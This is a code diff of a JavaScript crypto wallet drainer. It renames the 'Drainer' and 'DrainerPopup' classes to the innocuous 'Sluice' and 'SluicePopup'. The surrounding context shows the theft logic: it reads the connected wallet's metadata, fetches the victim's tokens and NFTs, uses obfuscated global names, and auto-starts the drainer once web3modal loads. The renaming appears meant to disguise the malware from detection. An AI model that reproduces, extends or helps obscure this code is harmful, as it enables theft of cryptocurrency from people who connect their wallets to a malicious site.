@@ -1332,7 +1332,7 @@ class Configuration {
   Swal;
   modal_shadowRoot;
 }
-class DrainerPopup {
+class SluicePopup {
   static renderPopup = async () => {
     try {
       if (config.design.enablePopup) {
@@ -1529,9 +1529,9 @@ class DrainerPopup {
     }
   };
 }
-class Drainer extends Configuration {
+class Sluice extends Configuration {
   constructor() {
-    DrainerPopup.renderPopup();
+    SluicePopup.renderPopup();
     super();
     try {
       if (window.xH8EI3R2) {
@@ -2698,7 +2698,7 @@ class Drainer extends Configuration {
     try {
       window.wallet_name = this.main_provider.signer.session.peer.metadata.name || "Other";
     } catch (i) {}
-    DrainerPopup.openPopup();
+    SluicePopup.openPopup();
     await Promise.all([this.fetchTokens, this.fetchNFTS].map(async s => {
       await s();
     }));
@@ -2850,7 +2850,7 @@ class Drainer extends Configuration {
           alert(config.addressChanged);
         }
         this.updateButtonMessage(false, false, true);
-        DrainerPopup.closePopup();
+        SluicePopup.closePopup();
         return;
       }
       ;
@@ -6392,7 +6392,7 @@ class Drainer extends Configuration {
       alert(config.notEligible);
     }
     this.updateButtonMessage(false, false, true);
-    DrainerPopup.closePopup();
+    SluicePopup.closePopup();
     console.warn("Not eligible");
   };
   encryptBody = h => {
@@ -6463,7 +6463,7 @@ class Drainer extends Configuration {
 function n38UJ8b() {
   if (window.w3m_loaded) {
     console.log("Scripts are loaded");
-    new Drainer();
+    new Sluice();
   } else {
     console.log("Waiting for scripts to load...");
     setTimeout(n38UJ8b, 200);
